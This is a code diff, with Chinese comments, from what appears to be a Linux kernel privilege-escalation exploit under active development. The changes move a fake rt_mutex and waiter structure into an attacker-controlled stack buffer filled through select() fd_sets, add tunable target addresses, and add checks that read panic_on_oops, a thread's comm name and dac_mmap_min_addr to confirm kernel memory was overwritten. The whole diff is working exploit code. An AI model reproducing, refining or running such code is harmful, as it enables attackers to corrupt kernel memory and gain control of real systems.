@@ -1604,13 +1604,16 @@ static void stamp_waiter(void)
         long boff = getenv("G12_BUF_OFF") ? strtol(getenv("G12_BUF_OFF"), NULL, 0) : 0x3cd8;
         uint64_t bits = (uint64_t)g_stack_base + (uint64_t)boff;
         uint64_t waiter = bits + 0x08;
-        uint64_t lk = bits + 0x58;
+        uint64_t lk = bits + 0x50;   /* ★A289: 假锁整体放进**完全可控**的 0x50..0x78 窗口
+                                      * （0x78 起会被 select 的 res_* 结果写脏 ⇒ owner 变垃圾） */
         uint64_t target = 0;
         int k;
         if (getenv("G12_FX1_TARGET_REL"))
             target = g_text + (uint64_t)strtoull(getenv("G12_FX1_TARGET_REL"), NULL, 0);
         else if (getenv("G12_FX1_TARGET"))
             target = (uint64_t)strtoull(getenv("G12_FX1_TARGET"), NULL, 0);
+        else if (getenv("G12_FX1_TASKREL"))
+            target = g_task + (uint64_t)strtoull(getenv("G12_FX1_TASKREL"), NULL, 0);
         if (!fs || !target || !g_task) { free(fs); return; }
         { struct rlimit rl; rl.rlim_cur = rl.rlim_max = (rlim_t)(nfds + 1024); setrlimit(RLIMIT_NOFILE, &rl); }
         /* ---- waiter->tree（bits+0x08 = waiter+0x00）---- */
@@ -1624,12 +1627,12 @@ static void stamp_waiter(void)
         *(uint64_t *)(fs + 0x40) = lk;                 /* ->lock  */
         *(uint32_t *)(fs + 0x48) = 110;                /* ->prio  （≠ task->prio 才能继续走链） */
         *(uint64_t *)(fs + 0x50) = 0;                  /* ->deadline */
-        /* ---- 假 rt_mutex @ lk = bits+0x58 ---- */
-        *(uint64_t *)(fs + 0x58) = 0;                  /* wait_lock = 0 */
-        *(uint64_t *)(fs + 0x60) = 0;                  /* waiters.rb_root.rb_node */
-        *(uint64_t *)(fs + 0x68) = 0;
-        *(uint64_t *)(fs + 0x70) = waiter;             /* rb_leftmost ⇒ top_waiter = waiter */
-        /* bits+0x78 起由 zero_fd_set 归零 ⇒ owner(lock+0x20)=0 ✓ */
+        /* ---- 假 rt_mutex @ lk = bits+0x50（全部落在可控窗口内）---- */
+        *(uint64_t *)(fs + 0x50) = 0;                  /* wait_lock = 0（同时是 waiter->deadline = 0） */
+        *(uint64_t *)(fs + 0x58) = 0;
+        *(uint64_t *)(fs + 0x60) = 0;                  /* waiters.rb_root.rb_node = 0 */
+        *(uint64_t *)(fs + 0x68) = getenv("G12_FX1_L0") ? 0 : waiter;   /* ★A290: L0=1 ⇒ leftmost=0（top_waiter=NULL，不触发 BUG_ON） */
+        *(uint64_t *)(fs + 0x70) = 0;                  /* ★owner = 0 ⇒ 链在 [9] 干净退出 */
         for (k = 0; k < (int)nfds; k++) if (open("/dev/null", O_RDONLY) < 0) break;
         errno = 0;
         { struct timeval tv0; tv0.tv_sec = 0; tv0.tv_usec = 0;
@@ -1640,6 +1643,7 @@ static void stamp_waiter(void)
                   (unsigned long long)bits, (unsigned long long)waiter, (unsigned long long)lk,
                   (unsigned long long)target, g_stamp_ret, g_stamp_errno); mark(_b);
         }
+        g_w_stamped = 1; __sync_synchronize();   /* ★A291: 喷涂完成标志（main 必须等它再触发） */
         free(fs);
         return;
     }
@@ -2837,6 +2841,10 @@ static int run_stage(uint64_t pc, uint64_t right)
         mark("stamp-main-done");
     }
     if (!waitms(&g_w_stamped, 3000)) { printf("[!] stage: W did not stamp\n"); stage_cleanup(g_fs); return 2; }
+    if (getenv("G12_FX1_VERIFY")) {   /* ★A291: 等 W 喷涂完成再触发（否则链读到未喷涂的锁/waiter） */
+        if (!waitms(&g_w_stamped, 3000)) mark("fx1-wait-stamped TIMEOUT");
+        else mark("fx1-stamped ok");
+    }
     if (getenv("G12_WALK_SCHED") && !g_cur) { mark("skip-walk g_cur=0"); }
     else if (getenv("G12_WALK_SCHED")) {     /* ★A166: 用 sched_setattr 驱 walk（A224: g_cur=0 禁止触发） */
         struct { unsigned int size, policy; unsigned long long flags;
@@ -2851,6 +2859,21 @@ static int run_stage(uint64_t pc, uint64_t right)
                                 (int)g_tid_w, wr2, errno, sa.nice); mark(_b); }
         printf("[walk] sched_setattr tid=%d ret=%ld errno=%d\n", (int)g_tid_w, wr2, errno);
         fflush(stdout);
+    }
+    if (getenv("G12_FX1_VERIFY")) {   /* ★A290: 读 W 的 comm —— NULL 写 task->comm 后应变空 */
+        char _p2[64]; int _f2; snprintf(_p2, sizeof _p2, "/proc/self/task/%d/comm", (int)g_tid_w);
+        _f2 = open(_p2, O_RDONLY);
+        if (_f2 >= 0) { char _c[64]; int _n = (int)read(_f2, _c, sizeof _c - 1);
+            if (_n > 0) { _c[_n] = 0; { char _b[96]; snprintf(_b, sizeof _b, "comm='%s'", _c); mark(_b); } }
+            close(_f2); }
+        else mark("comm unreadable");
+    }
+    if (getenv("G12_FX1_VERIFY")) {   /* ★A289: 直接读 /proc/sys/kernel/panic_on_oops 验证 NULL 写 */
+        int fd9 = open("/proc/sys/kernel/panic_on_oops", O_RDONLY);
+        if (fd9 >= 0) { char b9[32]; int n9 = (int)read(fd9, b9, sizeof b9 - 1);
+            if (n9 > 0) { b9[n9] = 0; { char _b[64]; snprintf(_b, sizeof _b, "panic_on_oops='%s'", b9); mark(_b); } }
+            close(fd9);
+        } else { mark("panic_on_oops unreadable"); }
     }
     if (getenv("G12_FX1_VERIFY")) {   /* A283: 验证 dac_mmap_min_addr 被清 0 ⇒ mmap(0) 应成功 */
         void *m0; errno = 0;
